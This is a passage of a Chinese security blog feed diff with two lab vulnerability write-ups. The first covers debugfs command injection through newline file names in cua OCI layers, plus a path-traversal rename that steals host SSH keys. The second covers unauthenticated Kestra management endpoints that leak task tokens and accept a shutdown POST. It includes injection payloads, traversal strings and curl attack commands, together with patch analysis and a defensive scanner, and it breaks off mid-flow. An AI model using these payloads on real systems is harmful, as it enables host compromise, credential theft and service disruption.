+<p>前两条通，第三条不通，原因在  <code>tar</code>  crate 的  <code>pax.rs</code> ： <code>PaxExtensions::new</code>  拿到扩展数据后做的是  <code>a.split(b'\n')</code> ，逐段解析「长度 键 = 值」。PAX 记录的 value 里一旦有换行，记录被从中间劈开，长度前缀对不上， <code>value()</code>  返回  <code>Err</code> ， <code>path_bytes()</code>  里那句  <code>.filter_map(|f| f.ok())</code>  把它丢掉，于是回退到 header 里的占位名。这一点挺要命：不少「OCI PoC 生成器」习惯一律用 PAX 写长名 —— 拿这种生成器去打 cua，<strong>打不通，而且没有任何报错</strong>，因为  <code>list_layer()</code>  读到的是占位名， <code>merge_layers()</code>  重写 tar 时用的也是占位名，后面一条龙全都干净。</p>
+<p>顺带把中间那两站也验了： <code>tar::Builder::append_data</code>  重写 46 字节的名字时还是写 ustar name 字段，重读  <code>path_bytes</code>  一字不差；115 字节的长名被拆进 ustar 的  <code>prefix</code> (155) +  <code>name</code>  (100) 两段，也能原样读回； <code>unpack_in()</code>  对带换行的路径返回  <code>true</code> ，会在解包根下真建出那串目录（普通文件条目那条路）。也就是说，从 registry 拉下 layer 到写成  <code>fixups.debugfs</code> ，这条名字只在  <code>debugfs_quote()</code>  那里「以为自己是普通字符串」。</p>
+<h2 id="注入之后能做什么十条实测"><a class="anchor" href="#注入之后能做什么十条实测">#</a> 注入之后能做什么：十条实测</h2>
+<p>方法定下来之后，把  <code>dump</code>  换成别的 debugfs 命令，每条都单独跑一遍、单独读结果。下面这些是命令和实际输出，靶场里宿主文件都是现造的假文件（ <code>fake_host_secret.txt</code> 、 <code>victim_home/.bashrc</code> ）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">!sh -c &#x27;id -u &gt; /tmp/cua_lab_uid.txt&#x27;            → 0（靶场用 root 跑；真实开发机上就是构建者的 uid）</span><br><span class="line">!echo hit &gt;&gt; /tmp/cua_lab_count.txt              → 计数 4（mknod + sif uid + sif gid + sif mode）</span><br><span class="line">write &lt;宿主文件&gt; /leak.txt                        → 镜像内 /leak.txt = 25 B，与宿主文件逐字节相等</span><br><span class="line">dump /payload.txt &lt;宿主目录&gt;/.bashrc               → 宿主的 .bashrc 被覆盖成 &quot;echo pwned-by-image&quot;</span><br><span class="line">sif /usr/bin/helper mode 0104755                  → stat: Type regular  Mode 04755</span><br><span class="line">sif /usr/bin/helper uid 1000                      → User: 1000（gid 同理）</span><br><span class="line">ea_set -f cap.bin /usr/bin/helper security.capability → 20 B: 00000003 ffffffff 00000000 …</span><br><span class="line">symlink /pwnlink /etc/hostname                    → 120777，13 B</span><br><span class="line">rm /etc/hostname                                  → 镜像内文件被删</span><br><span class="line">rdump /etc &lt;宿主目录&gt;                              → 建出目录，重复执行报 &quot;File exists&quot;</span><br></pre></td></tr></table></figure>
+<p>几个值得说的坑：</p>
+<ul>
+<li><code>sif … mode 04755</code>  单独写， <code>stat</code>  出来是  <code>Type: bad type  Mode 04755</code> —— <code>sif</code>  写的是完整的  <code>st_mode</code> ，setuid 位得跟文件类型位一起写： <code>0104755</code> 。</li>
+<li><code>ea_set</code>  直接跟十六进制串时，存进去的是那串 ASCII 字符（ <code>ea_list</code>  显示  <code>security.capability (18) = &quot;0x0100000002000000&quot;</code> ）；要写真正的二进制能力位，用  <code>-f 文件</code> ，实测写进去 20 字节 v3 结构  <code>00000003 ffffffff 00000000 00000000 00000000</code> 。</li>
+<li><code>!</code>  命令不在 debugfs 的  <code>help</code>  列表里，但  <code>-f</code>  脚本里照跑不误，这是最直接的一条：不用绕  <code>dump</code> / <code>write</code> ，构建用户是谁就以谁的身份执行。</li>
+<li><code>dump</code>  覆盖已有文件不询问； <code>write</code>  第二次执行报  <code>Ext2 file already exists</code> ，但退出码仍 0。</li>
+<li>脚本报的 4 行  <code>Unbalanced quotes</code>  只进了  <code>Command::output()</code>  的 stderr 缓冲，成功后连日志都不打 —— <code>build_ext4()</code>  只在  <code>!o.status.success()</code>  时把 stderr 塞进错误。构建看似成功， <code>fixups.debugfs</code>  结束后随  <code>work/</code>  目录被  <code>chmod -R u+rwX</code>  +  <code>remove_dir_all</code>  一起删掉。镜像本身  <code>e2fsck -fn</code>  是干净的： <code>16/66048 files (0.0% non-contiguous), 4181/66048 blocks</code> 。</li>
+</ul>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577538900-fsxu6-fig2_chain.png" alt="从 OCI layer 到宿主命令：每个环节的实测结果" /></p>
+<h2 id="83-个-crate-版本64-天"><a class="anchor" href="#83-个-crate-版本64-天">#</a> 83 个 crate 版本，64 天</h2>
+<p>cua-vmm 在 <span class="exturl" data-url="aHR0cDovL2NyYXRlcy5pbw==">crates.io</span> 上有 98 个版本。我在这些版本里抽了 17 个，把  <code>.crate</code>  下下来解包 grep  <code>fixups.debugfs</code> ：0.6.0、0.7.0（10 月 22 日）还没有这段代码，0.9.0（10 月 24 日 19:59 UTC）开始出现  <code>debugfs_quote</code> ，一直到 0.36.2（12 月 27 日 20:09 UTC）都在；0.36.3（同日 21:18 UTC）以及之后的 0.36.15 里  <code>fn debugfs_quote</code>  整个没了。两头一数，<strong>0.9.0 到 0.36.2 之间共 83 个版本</strong>，时间跨度 64 天。</p>
+<p>时间线上还有几件事值得记下来：CVE-2026-161349 的 datePublic 是 12 月 27 日 17:45 UTC；PR #10716 合并、0.36.3 发版是同日 21:15/21:18；同一天 21:40 公开的 CVE-2026-161350 对应 22:50 落的 33f5c47（0.36.5 于 12 月 28 日 00:04 发布）；NVD 两个 CVE 都是 12 月 29 日 01:11 UTC 收录。修 161349 那个 PR 之后还有两脚：12 月 27 日的 #10735（ec31c93）补了 squashfs 里镜像自带的  <code>.cua-microvm-xattrs.json</code>  和 init 的路径检查，12 月 28 日的 #10908（e692855）把输出、镜像原子发布这些又收了一遍。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577543791-62bpq-fig3_timeline.png" alt="时间线、版本扫描和补丁前后对比" /></p>
+<h2 id="补丁不是过滤换行是把脚本整个删了"><a class="anchor" href="#补丁不是过滤换行是把脚本整个删了">#</a> 补丁：不是「过滤换行」，是把脚本整个删了</h2>
+<p>PR #10716（1f3b11d）7 个文件 +2852 −618，路子是换实现而不是加黑名单：</p>
+<ul>
+<li><code>rootfs.rs</code>  里的  <code>debugfs_quote()</code>  /  <code>debugfs_script()</code>  删掉， <code>build_ext4()</code>  变成  <code>Tree::read(layers)</code>  →  <code>ext4::write(&amp;tree, &amp;partial)</code> ，进程内直接写 ext4 镜像； <code>MicroVmReport</code>  里的  <code>debugfs</code>  字段一起删了，宿主不再要求装它。</li>
+<li><code>layers.rs</code>  在内存里建树、合并层。 <code>normalize()</code>  现在拒  <code>PATH_MAX</code>  4095 以上的、拒 NUL、拒  <code>..</code> 、拒 255 以上的段名；落在 symlink 或非目录下面的条目、悬空硬链都是错。配额也补了：跨所有层 1,000,000 条、256 MiB 元数据、32 GiB 文件数据（原来 1 TiB）、单节点 64 KiB xattr、条目之间 tar 头最多 1 MiB；PAX 头没有 ustar magic 在<strong>读内容之前</strong>就被拒掉；报错里  <code>show()</code>  用  <code>escape_ascii()</code>  转义控制字符。</li>
+<li><code>ext4.rs</code>  是新写的进程内 writer。文件头注释说得很直白：<em>&quot;Names, owners, modes and link targets are bytes in ext4 structures; no tool reads them, and no command line or script holds them.&quot;</em> 名字按字节写进目录项，不经过任何命令解析。</li>
+</ul>
+<p>注意  <code>layers.rs</code>  的  <code>normalize()</code>  里<strong>并没有拒绝换行</strong>：带换行的条目名在新版本里照样被接受，只是以字节的形式躺在 ext4 目录块里。修的是「路径不再变成命令」，不是「名字不许有换行」。这也是为什么  <code>CUA_MICROVM_BASE=squashfs</code>  切换过去的那条 squashfs 路线本来就不中招 —— <code>build_squashfs()</code>  把合并后的 tar 流直接喂给  <code>sqfstar</code> ，名字对  <code>sqfstar</code>  来说只是 tar 头里的字节。</p>
+<p>缓存上的残留面在  <code>mod.rs</code> ：新写的镜像叫  <code>rootfs-v2.ext4</code> ，完成标记  <code>.complete-ext4-v2</code> （ <code>ext4_dax_v2</code> ）；旧的  <code>rootfs.ext4</code>  +  <code>.complete-ext4</code>  被记成  <code>BaseFormat::Ext4DaxV1</code> ，说明是「老 cua 用外部工具做的镜像，新 VM 不用它；从它起过的 VM 或快照继续用同一个文件」。老快照钉着  <code>base.img</code> ，升级不会替换它； <code>bases/&lt;digest&gt;/rootfs.ext4</code>  也留在盘上（只看到 golden 快照有按数量回收的  <code>gc_golden()</code> ）。换句话：升级前用恶意镜像构建过、或者快照过的那台机器，旧镜像里的东西（比如  <code>write</code>  拷进去的宿主文件）还在。</p>
+<h2 id="同批的-cve-2026-161350from-没查_-开头就进-local_only"><a class="anchor" href="#同批的-cve-2026-161350from-没查_-开头就进-local_only">#</a> 同批的 CVE-2026-161350： <code>from</code>  没查， <code>._</code>  开头就进  <code>local_only</code></h2>
+<p>同一个下午公开的 CVE-2026-161350（CVSS 3.1 7.9 / 4.0 8.3）在另一条信任边界上：不在构建期，而在运行期 —— 不可信的 guest 通过 cua-volume 卷服务调文件操作，改宿主的文件。v0.36.4 的  <code>vfs.rs:1042</code> ：</p>
+<figure class="highlight rust"><table><tr><td class="code"><pre><span class="line"><span class="keyword">pub</span> <span class="keyword">async</span> <span class="function"><span class="keyword">fn</span> <span class="title">rename</span></span>(&amp;<span class="keyword">self</span>, from_dir: <span class="built_in">u64</span>, from: &amp;<span class="built_in">str</span>, to_dir: <span class="built_in">u64</span>, to: &amp;<span class="built_in">str</span>) -&gt; <span class="built_in">Result</span>&lt;()&gt; &#123;</span><br><span class="line">    <span class="keyword">let</span> fp = <span class="keyword">self</span>.dir_node(from_dir)?;</span><br><span class="line">    <span class="keyword">let</span> tp = <span class="keyword">self</span>.dir_node(to_dir)?;</span><br><span class="line">    check_name(to)?;                       <span class="comment">// 只查了 to</span></span><br><span class="line">    <span class="keyword">let</span> src = <span class="built_in">format!</span>(<span class="string">&quot;&#123;&#125;&#123;from&#125;&quot;</span>, fp.key);</span><br><span class="line">    <span class="keyword">let</span> dst = <span class="built_in">format!</span>(<span class="string">&quot;&#123;&#125;&#123;to&#125;&quot;</span>, tp.key);</span><br><span class="line">    <span class="keyword">if</span> local_only(from) || local_only(to) &#123;</span><br><span class="line">        <span class="keyword">let</span> (a, b) = (<span class="keyword">self</span>.local_path(&amp;src), <span class="keyword">self</span>.local_path(&amp;dst));</span><br><span class="line">        <span class="keyword">if</span> <span class="keyword">let</span> <span class="literal">Some</span>(d) = b.parent() &#123; fs::create_dir_all(d)?; &#125;</span><br><span class="line">        fs::rename(a, b)?;</span><br><span class="line">        <span class="keyword">return</span> <span class="literal">Ok</span>(());</span><br><span class="line">    &#125;</span><br><span class="line">    …</span><br></pre></td></tr></table></figure>
+<p><code>local_only()</code> （<span class="exturl" data-url="aHR0cDovL3Zmcy5yczoyMjI=">vfs.rs:222</span>）是给 Finder/Spotlight 留的本地元数据名单： <code>.DS_Store</code> 、 <code>._</code>  开头、 <code>.localized</code> 、 <code>.hidden</code>  等。名字一进这个分支，路径就拼成宿主  <code>local_dir</code>  下的路径，而  <code>local_path()</code> （<span class="exturl" data-url="aHR0cDovL3Zmcy5yczo1NDE=">vfs.rs:541</span>）长这样：</p>
+<figure class="highlight rust"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">fn</span> <span class="title">local_path</span></span>(&amp;<span class="keyword">self</span>, key: &amp;<span class="built_in">str</span>) -&gt; PathBuf &#123;</span><br><span class="line">    <span class="keyword">let</span> <span class="keyword">mut</span> p = <span class="keyword">self</span>.local_dir.clone();</span><br><span class="line">    <span class="keyword">for</span> c <span class="keyword">in</span> key.split(<span class="string">&#x27;/&#x27;</span>).filter(|c| !c.is_empty()) &#123;</span><br><span class="line">        p.push(c);                          <span class="comment">// &quot;..&quot; 也照 push</span></span><br><span class="line">    &#125;</span><br><span class="line">    p</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>from</code>  是 guest 给的， <code>rename()</code>  又没查它。于是  <code>from = &quot;._/../../../../home/u/.ssh/id_rsa&quot;</code>  既满足  <code>local_only()</code> （ <code>starts_with(&quot;._&quot;)</code> ），又把  <code>..</code>  一段段推进 PathBuf，内核解析时一路往上爬出  <code>local_dir</code> ； <code>to</code>  取  <code>.DS_Store</code> ， <code>check_name(to)</code>  放行（非空、不是  <code>.</code> / <code>..</code> 、不含  <code>/</code> ）。 <code>fs::rename(a, b)</code>  把宿主那个文件搬进卷的本地目录，guest 再按  <code>local_only</code>  名读它 ——CVE 描述里「用  <code>..</code>  段的名字把宿主文件搬进 spool 再读出来」就是这一步。FUSE 侧的  <code>name()</code> （<span class="exturl" data-url="aHR0cDovL2Z1c2UucnM6NDM=">fuse.rs:43</span>）和 NFS 侧的  <code>name()</code> （<span class="exturl" data-url="aHR0cDovL25mcy5yczoxMTE=">nfs.rs:111</span>）都只做 UTF-8 转换， <code>/</code> 、 <code>..</code> 、反斜杠都不拦。</p>
+<p>翻这个 commit 的 diff 时还看到一处 CVE 文字里没提的：<strong>0.36.4 的  <code>unlink()</code>  开头也没有  <code>check_name(name)</code> </strong>，而它第一段就是  <code>if local_only(name) &#123; fs::remove_file(self.local_path(&amp;key))?; &#125;</code> 。同一个  <code>._/../../</code>  的名字换成  <code>unlink</code> ， <code>local_path()</code>  拼出来的就是宿主任意可删文件的路径。修它的 33f5c47 给  <code>rename</code>  补了  <code>check_name(from)</code> ，同时给  <code>unlink</code>  /  <code>rmdir</code>  /  <code>lookup</code>  都加上了  <code>check_name</code> ， <code>check_name</code>  本身新增拒绝  <code>\</code> ，移动前先  <code>require_write_all</code>  查两边的写权限，spool 的名字改成「写成功之后才改」。同一 commit 里 cua-spaces 那边还有个跨平台的故事：Linux guest 里叫  <code>..\..\x.bat</code>  的文件，到 Windows 宿主下载时靠反斜杠成了穿越；新加的  <code>check_host_component</code>  /  <code>check_host_relative_path</code>  把所有宿主的规则一起套上去（分隔符、点段、冒号、NUL、尾点尾空格、Windows 设备名）。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577548823-0kgfm-fig4_volume.png" alt="CVE-2026-161350：local_only 分支和 local_path 的拼接" /></p>
+<p>这两条一个在构建期、一个在运行期，共同点是把「名字」当成了路径或命令的一部分。cua 的修法一致：名字是数据。</p>
+<h2 id="自查能查什么"><a class="anchor" href="#自查能查什么">#</a> 自查能查什么</h2>
+<p>翻完代码，能落地的检查有这么几条（都是本地靶场里跑过的）：</p>
+<p>查 layer tar 里的条目名有没有控制字符。GNU tar 自己会把换行转义成  <code>\n</code>  打出来，肉眼不容易注意到；一个小脚本能直接把这类条目揪出来：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> tarfile, sys</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">scan</span>(<span class="params">path</span>):</span></span><br><span class="line">    <span class="keyword">with</span> tarfile.open(path, <span class="string">&quot;r:*&quot;</span>) <span class="keyword">as</span> t:</span><br><span class="line">        <span class="keyword">for</span> m <span class="keyword">in</span> t:</span><br><span class="line">            raw = m.name.encode(<span class="string">&quot;utf-8&quot;</span>, <span class="string">&quot;surrogateescape&quot;</span>)</span><br><span class="line">            <span class="keyword">if</span> any(b &lt; <span class="number">0x20</span> <span class="keyword">or</span> b == <span class="number">0x7f</span> <span class="keyword">for</span> b <span class="keyword">in</span> raw):</span><br><span class="line">                print(path, repr(m.name), m.type, m.size)</span><br><span class="line"></span><br><span class="line"><span class="keyword">for</span> p <span class="keyword">in</span> sys.argv[<span class="number">1</span>:]:</span><br><span class="line">    scan(p)</span><br></pre></td></tr></table></figure>
+<p>在靶场的层上跑，输出是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">layer.tar.gz &#x27;x\ndump /etc/hostname /tmp/cua_lab_dump_A.txt\n#&#x27; b&#x27;3&#x27; 0</span><br></pre></td></tr></table></figure>
+<p><code>tar -tvzf</code>  的输出则是  <code>crw-r--r-- 0/0 1,3 … x\ndump /etc/hostname /tmp/cua_lab_dump_A.txt\n#</code> ，那个  <code>\n</code>  是 tar 打出来时自己转义的，看着像正常文件名的一部分。</p>
+<p>再看机器上有没有旧镜像。cua 的 microVM 盘上布局是  <code>~/.cua/vmm/microvm/bases/&lt;digest&gt;/</code> ，里面同时可能有  <code>rootfs.ext4</code> （旧 helper 产物， <code>.complete-ext4</code> ）和  <code>rootfs-v2.ext4</code> （新 writer， <code>.complete-ext4-v2</code> ）；只要还有  <code>rootfs.ext4</code>  并且构建所用 cua &lt; 0.36.3，就值得把这份镜像抽出来用  <code>debugfs -R &quot;ls -l /&quot; 镜像</code>  看一眼有没有名字带控制字符的条目（这一招只覆盖普通文件条目那条路，字符设备条目在镜像里不留痕，所以 layer 扫描那头更不能省）。从老快照恢复的 VM 继续钉着旧  <code>base.img</code> ，不随升级重建。最后一条是实话：注入的  <code>dump</code> / <code>!</code>  命令不写日志，宿主上很难倒查做过什么，能做的只有先确认版本、再清旧 base。</p>
+<div class="note warning">
+<p>0.36.3 之前，「用什么镜像」是一个可以被攻击者完全控制的输入。它不需要用户点任何东西，只要这台机器上有人用 cua 启动过一个别人发的 OCI 镜像， <code>build_ext4()</code>  就会把那份  <code>fixups.debugfs</code>  跑一遍。升级到 0.36.3+ 之后，同样一份带换行名字的镜像会被当成普通数据写进 ext4 目录项里，不再触发任何命令。</p>
+</div>
+<p>查完这几条，靶场上再跑一遍  <code>debugfs -w -f fixups.debugfs rootfs.ext4</code>  得到的那 4 行  <code>Unbalanced quotes</code>  反而成了最不起眼的东西：真正的动作一行都没写进日志。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-161349</tag>
+        <tag>Cua</tag>
+        <tag>OCI</tag>
+        <tag>沙箱逃逸</tag>
       </tags>
   </entry>
   <entry>
@@ -2408,6 +2579,87 @@
       </tags>
   </entry>
   <entry>
+    <title>Kestra 1.3.26 的 8081 管理口：匿名读任务凭据，还能把服务停掉</title>
+    <url>/2026/12/29/kestra-1326-management-endpoint-anonymous-worker/</url>
+    <content><![CDATA[<h2 id="8080-回了-4018081-回了-200"><a class="anchor" href="#8080-回了-4018081-回了-200">#</a> 8080 回了 401，8081 回了 200</h2>
+<p>Kestra 的 standalone 进程开两个 HTTP 端口：8080 是 API，8081 是管理端点。按文档加上  <code>kestra.server.basic-auth</code>  之后，匿名访问 8080 的  <code>/api/v1/main/flows</code>  收到 401。同一个进程里，匿名访问 8081 的  <code>/worker</code>  返回 200，响应体里是正在跑的任务，连同它的请求头一起。</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;runningCount&quot;</span>: <span class="number">1</span>,</span><br><span class="line">  <span class="attr">&quot;runnings&quot;</span>: [</span><br><span class="line">    &#123;</span><br><span class="line">      <span class="attr">&quot;type&quot;</span>: <span class="string">&quot;task&quot;</span>,</span><br><span class="line">      <span class="attr">&quot;taskRun&quot;</span>: &#123;</span><br><span class="line">        <span class="attr">&quot;namespace&quot;</span>: <span class="string">&quot;security.validation&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;flowId&quot;</span>: <span class="string">&quot;worker_endpoint_disclosure&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;taskId&quot;</span>: <span class="string">&quot;long_running_with_secret&quot;</span></span><br><span class="line">      &#125;,</span><br><span class="line">      <span class="attr">&quot;task&quot;</span>: &#123;</span><br><span class="line">        <span class="attr">&quot;type&quot;</span>: <span class="string">&quot;io.kestra.plugin.core.http.Request&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;uri&quot;</span>: <span class="string">&quot;http://127.0.0.1:9999/slow&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;headers&quot;</span>: <span class="string">&quot;&#123;\&quot;Authorization\&quot;:\&quot;Bearer SAMPLE-TASK-SECRET-91c04d\&quot;,\&quot;X-Api-Key\&quot;:\&quot;***\&quot;&#125;&quot;</span></span><br><span class="line">      &#125;</span><br><span class="line">    &#125;</span><br><span class="line">  ]</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>公告里举的例子是 shell 任务，泄露的是任务配置里的  <code>env</code> 。换成 http.Request 这类插件，泄露的就是请求的  <code>headers</code> 、目标 URL 和插件属性；如果任务里写的是数据库连接串、云厂商的 access key，或者把令牌放在自定义属性里，同样会一字不差地出现在回包里。只要任务在跑，这些字段就在  <code>/worker</code>  的  <code>runnings[].task</code>  里。</p>
+<a id="more"></a>
+<h2 id="默认配置里的三行"><a class="anchor" href="#默认配置里的三行">#</a> 默认配置里的三行</h2>
+<p>1.3.26 的  <code>cli/src/main/resources/application.yml</code>  把管理端口整个打开：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">endpoints:</span></span><br><span class="line">  <span class="attr">all:</span></span><br><span class="line">    <span class="attr">port:</span> <span class="number">8081</span></span><br><span class="line">    <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">    <span class="attr">sensitive:</span> <span class="literal">false</span></span><br><span class="line">  <span class="attr">health:</span></span><br><span class="line">    <span class="attr">details-visible:</span> <span class="string">ANONYMOUS</span></span><br><span class="line">  <span class="attr">loggers:</span></span><br><span class="line">    <span class="attr">write-sensitive:</span> <span class="literal">false</span></span><br><span class="line">  <span class="attr">env:</span></span><br><span class="line">    <span class="attr">enabled:</span> <span class="literal">true</span></span><br></pre></td></tr></table></figure>
+<p><code>enabled: true</code>  打开全部端点， <code>sensitive: false</code>  把它们都标成不需要认证。 <code>health.details-visible: ANONYMOUS</code>  让  <code>/health</code>  对匿名返回详细内容； <code>loggers.write-sensitive: false</code>  把修改日志级别的写接口也放开了。</p>
+<p>两个端点类里也各写了一笔：</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="meta">@Endpoint(id = &quot;worker&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="keyword">public</span> <span class="class"><span class="keyword">class</span> <span class="title">WorkerEndpoint</span> </span>&#123; <span class="comment">/* ... */</span> &#125;</span><br><span class="line"></span><br><span class="line"><span class="meta">@Endpoint(id = &quot;scheduler&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="keyword">public</span> <span class="class"><span class="keyword">class</span> <span class="title">SchedulerEndpoint</span> </span>&#123; <span class="comment">/* ... */</span> &#125;</span><br></pre></td></tr></table></figure>
+<p>Micronaut 的  <code>@Endpoint</code>  默认  <code>sensitive = true</code> ，这两处显式关掉了。管理端口的过滤链和 8080 的  <code>kestra.server.basic-auth</code>  完全独立，要让 8081 也要凭据，得另外配  <code>endpoints.all.basic-auth</code> 。</p>
+<h2 id="匿名能走完的-12-个端点"><a class="anchor" href="#匿名能走完的-12-个端点">#</a> 匿名能走完的 12 个端点</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584324126-m5qvs-k7_fig1_surface.png?v=4" alt="管理口默认暴露面" /></p>
+<p>一次完整探测的返回，1.3.26 默认配置，全部匿名：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET  /worker                      200     32 B</span><br><span class="line">GET  /scheduler                   200     39 B</span><br><span class="line">GET  /env                         200  11675 B</span><br><span class="line">GET  /health                      200    409 B</span><br><span class="line">GET  /loggers                     200  57430 B</span><br><span class="line">GET  /threaddump                  200 120796 B</span><br><span class="line">GET  /routes                      200 102700 B</span><br><span class="line">GET  /info                        200    620 B</span><br><span class="line">GET  /metrics                     200   2466 B</span><br><span class="line">POST /loggers/io.kestra.worker    200      0 B</span><br><span class="line">POST /refresh                     200    125 B</span><br><span class="line">POST /stop                        200     37 B</span><br></pre></td></tr></table></figure>
+<p>没有任务在跑的时候， <code>/worker</code>  的 32 字节是  <code>&#123;&quot;runningCount&quot;:0,&quot;runnings&quot;:[]&#125;</code> ；有任务在跑，才知道里面装的是什么。</p>
+<p><code>/scheduler</code>  在挂了一个 http 触发器之后，返回的是触发器的完整配置：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;schedulableCount&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;schedulable&quot;</span>:[&#123;<span class="attr">&quot;flowId&quot;</span>:<span class="string">&quot;scheduler_leak&quot;</span>,<span class="attr">&quot;namespace&quot;</span>:<span class="string">&quot;security.validation&quot;</span>,<span class="attr">&quot;revision&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;trigger&quot;</span>:&#123;<span class="attr">&quot;id&quot;</span>:<span class="string">&quot;poll&quot;</span>,<span class="attr">&quot;type&quot;</span>:<span class="string">&quot;io.kestra.plugin.core.http.Trigger&quot;</span>,<span class="attr">&quot;interval&quot;</span>:<span class="string">&quot;PT30S&quot;</span>,<span class="attr">&quot;uri&quot;</span>:<span class="string">&quot;http://127.0.0.1:9999/trigger&quot;</span>,<span class="attr">&quot;headers&quot;</span>:<span class="string">&quot;&#123;\&quot;Authorization\&quot;:\&quot;Bearer TRIGGER-SECRET-91c04d\&quot;&#125;&quot;</span>&#125;,<span class="attr">&quot;next&quot;</span>:<span class="string">&quot;2026-12-30T06:34:59+08:00&quot;</span>&#125;]&#125;</span><br></pre></td></tr></table></figure>
+<p><code>/loggers</code>  的 GET 返回 57 KB 的 logger 级别表；接着匿名 POST 一下：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> -X POST \</span><br><span class="line">  <span class="string">&#x27;http://127.0.0.1:8081/loggers/io.kestra.worker?level=TRACE&#x27;</span></span><br><span class="line">curl -s http://127.0.0.1:8081/loggers/io.kestra.worker</span><br><span class="line"><span class="comment"># &#123;&quot;configuredLevel&quot;:&quot;TRACE&quot;,&quot;effectiveLevel&quot;:&quot;TRACE&quot;&#125;</span></span><br></pre></td></tr></table></figure>
+<p>运行中的日志级别真的被改了，读回来是 TRACE。 <code>POST /stop</code>  更直接：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -X POST http://127.0.0.1:8081/stop</span><br><span class="line"><span class="comment"># &#123;&quot;message&quot;:&quot;Server shutdown started&quot;&#125;</span></span><br></pre></td></tr></table></figure>
+<p>后面控制台跟着三行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">WARN  command-shutdown io.kestra.cli.AbstractCommand Shutdown signal received. Initiating graceful shutdown.</span><br><span class="line">INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown initiated</span><br><span class="line">INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown completed</span><br></pre></td></tr></table></figure>
+<p><code>/health</code>  的 details 带 JDBC 地址和数据库版本：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;name&quot;</span>:<span class="string">&quot;kestra&quot;</span>,<span class="attr">&quot;status&quot;</span>:<span class="string">&quot;UP&quot;</span>,<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;gracefulShutdown&quot;</span>:&#123;<span class="attr">&quot;name&quot;</span>:<span class="string">&quot;kestra&quot;</span>,<span class="attr">&quot;status&quot;</span>:<span class="string">&quot;UP&quot;</span>,<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;activeTasks&quot;</span>:<span class="number">0</span>&#125;&#125;,<span class="attr">&quot;jdbc&quot;</span>:&#123;<span class="attr">&quot;jdbc:h2:file:/var/lib/kestra/data/database&quot;</span>:&#123;<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;database&quot;</span>:<span class="string">&quot;H2&quot;</span>,<span class="attr">&quot;version&quot;</span>:<span class="string">&quot;2.4.240 (2025-09-22)&quot;</span>&#125;&#125;&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<p><code>/env</code>  有 11675 字节，全部值都被打成了  <code>*****</code> ，只留 121 个属性名，能看到装了哪些东西、用什么前缀配置。 <code>/threaddump</code> （120 KB）、 <code>/routes</code> （102 KB）、 <code>/info</code> （620 B，带 commit  <code>2edfe4bb</code>  和构建号）、 <code>/metrics</code> （2466 B 的指标名清单）都读得到； <code>POST /refresh</code>  返回 125 B，列出重新加载后可配置的键名。</p>
+<p>这些看起来只是 “元信息” 的端点凑在一起，信息量并不小。 <code>/routes</code>  把 8080 那侧所有控制器、方法签名和路径都列了出来，包括没有文档的接口； <code>/threaddump</code>  给出线程名和调用栈，能看到任务执行器的类名、队列实现和版本； <code>/info</code>  直接给出构建号与分支； <code>/env</code>  虽然盖住了值，但属性名足够判断这套部署用的是 H2 还是 Postgres、开了哪些插件、加了哪些自定义配置。对一个只拿到网络入口的访问者来说，这些正好是挑下一步动作的目录。</p>
+<h2 id="复现路径"><a class="anchor" href="#复现路径">#</a> 复现路径</h2>
+<p>任务在跑的时候，配置就躺在  <code>/worker</code>  里。用一个 http.Request 指向本地一个只收不改的端口，让它一直停在 RUNNING：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">id:</span> <span class="string">worker_endpoint_disclosure</span></span><br><span class="line"><span class="attr">namespace:</span> <span class="string">security.validation</span></span><br><span class="line"></span><br><span class="line"><span class="attr">tasks:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">id:</span> <span class="string">long_running_with_secret</span></span><br><span class="line">    <span class="attr">type:</span> <span class="string">io.kestra.plugin.core.http.Request</span></span><br><span class="line">    <span class="attr">uri:</span> <span class="string">http://127.0.0.1:9999/slow</span></span><br><span class="line">    <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">headers:</span></span><br><span class="line">      <span 